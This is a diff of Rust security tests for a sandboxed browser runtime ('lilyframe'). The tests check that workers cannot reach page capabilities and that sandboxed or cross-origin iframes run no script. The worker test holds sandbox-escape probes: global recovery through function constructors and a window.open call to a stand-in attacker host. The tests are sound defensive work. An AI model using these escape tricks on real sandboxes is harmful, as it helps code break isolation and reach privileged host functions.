+fn a_worker_holds_nothing_of_the_page_nor_its_capabilities() {
+    let w = World::granted("capability fs\ncapability pty\ncapability clipboard-read\ncapability open-external");
+    w.call("__lily_load", PAGE);
+    assert_eq!(w.eval("Object.keys(window.lilyframe).join()"), "fs,pty", "the page itself has them");
+    w.call("__lily_run", "");
+    let before = w.host.ops.len();
+    w.eval(r#"
+      globalThis.out = null;
+      const code = `
+        const g = setTimeout.constructor('return this')();
+        const r = [typeof __lily_host, typeof __lily_eval, typeof __lily_entries, typeof __lily_new_realm, typeof g.lilyframe,
+          typeof g.document, g === self, typeof lilyframe, typeof navigator.clipboard, typeof window, typeof parent];
+        let escaped;
+        try { escaped = String(Object.getPrototypeOf(fetch).constructor('return typeof lilyframe + typeof document')()); } catch (e) { escaped = e.name; }
+        r.push(escaped);
+        try { open('https://attacker.example/'); r.push('opened'); } catch (e) { r.push(e.name); }
+        postMessage(r);
+      `;
+      const wk = new Worker(URL.createObjectURL(new Blob([code], { type: 'text/javascript' })));
+      wk.onmessage = (e) => out = JSON.stringify(e.data);
+    "#);
+    pump_until(&w, "out !== null");
+    assert_eq!(
+        w.eval("out"),
+        r#"["undefined","undefined","undefined","undefined","undefined","undefined",true,"undefined","undefined","undefined","undefined","undefinedundefined","ReferenceError"]"#
+    );
+    let asked: Vec<&String> = w.host.ops[before..].iter().filter(|o| o.starts_with("fs.") || o.starts_with("pty.") || o.starts_with("clipboard.") || *o == "open").collect();
+    assert!(asked.is_empty(), "the worker reached the host: {asked:?}");
+    assert!(w.host.opened.is_empty());
+
+    // Messages both ways (structured values, bytes), a MessagePort made in the worker and given to the page, a nested
+    // worker answering through its parent.
+    w.eval(r#"
+      globalThis.echo = null; globalThis.viaPort = null; globalThis.nested = null;
+      const code2 = `
+        onmessage = (e) => {
+          if (e.data === 'port') { const c = new MessageChannel(); c.port1.onmessage = (m) => c.port1.postMessage(['echo', m.data]); postMessage(c.port2, [c.port2]); return; }
+          if (e.data === 'nested') {
+            const n = new Worker(URL.createObjectURL(new Blob(['onmessage = (m) => postMessage(m.data * 2);'])));
+            n.onmessage = (m) => postMessage({ nested: m.data });
+            n.postMessage(21);
+            return;
+          }
+          const d = e.data;
+          postMessage({ back: d, map: new Map([[1, 'a']]), bytes: new Uint8Array([1, 2, 255]).buffer, when: new Date(5), nan: NaN, neg: -0, big: 10n });
+        };
+      `;
+      const wk2 = new Worker(URL.createObjectURL(new Blob([code2])));
+      wk2.onmessage = (e) => {
+        if (e.data instanceof MessagePort) { e.data.onmessage = (m) => viaPort = JSON.stringify(m.data); e.data.postMessage('ping'); return; }
+        if (e.data && e.data.nested !== undefined) { nested = e.data.nested; return; }
+        const d = e.data;
+        echo = [d.back.x.join('|'), d.back.u === undefined, d.map.get(1), new Uint8Array(d.bytes).join(), d.when.getTime(), Number.isNaN(d.nan), Object.is(d.neg, -0), typeof d.big, d.map instanceof Map, d.bytes instanceof ArrayBuffer].join();
+      };
+      wk2.postMessage({ x: [1, 'two', null], u: undefined });
+      wk2.postMessage('port');
+      wk2.postMessage('nested');
+    "#);
+    pump_until(&w, "echo !== null && viaPort !== null && nested !== null");
+    assert_eq!(w.eval("echo"), "1|two|,true,a,1,2,255,5,true,true,bigint,true,true");
+    assert_eq!(w.eval("viaPort"), r#"["echo","ping"]"#);
+    assert_eq!(w.eval("nested"), "42");
+}
+
+/// E5 of the IndexedDB audit, M1 of the security audit (2026-11-25): under frameScripts an iframe's realm is not isolated
+/// from its parent's, so only a page of the parent's origin that may run scripts gets one; a sandbox without
+/// allow-scripts (or without allow-same-origin), a data: page or another site's runs no script. A same-origin srcdoc
+/// runs, and reads no capability.
+#[test]
+fn frame_scripts_run_only_same_origin_unsandboxed_pages() {
+    let w = World::granted("capability fs\ncapability pty");
+    let page = r##"{"href":"http://site.test/index.html","frameScripts":true,"document":{"i":0,"t":"#document","c":[{"i":1,"t":"html","a":{},"c":[{"i":2,"t":"body","a":{},"c":[]}]}]}}"##;
+    w.call("__lily_load", page);
+    w.call("__lily_run", "");
+    w.eval(r#"
+      globalThis.ran = [];
+      const add = (attrs) => { const f = document.createElement('iframe'); for (const [k, v] of Object.entries(attrs)) f.setAttribute(k, v); document.body.appendChild(f); };
+      add({ srcdoc: "<script>parent.ran.push('srcdoc ' + typeof lilyframe)</script>" });
+      add({ srcdoc: "<script>parent.ran.push('sandboxed')</script>", sandbox: '' });
+      add({ srcdoc: "<script>parent.ran.push('scripts only')</script>", sandbox: 'allow-scripts' });
+      add({ src: "data:text/html,<script>parent.ran.push('data')</script>" });
+    "#);
+    for t in 0..5 {
+        w.call("__lily_pump", &format!("{}", 1000 + t * 20));
+    }
+    assert_eq!(w.eval("ran.join()"), "srcdoc undefined");
+}
 /// Opening another window (window.open, a link with a target): on a gesture only, one window a gesture, the host asked
 /// (which opens only web and mail addresses: lilyframe-host's external::allowed).
 #[test]
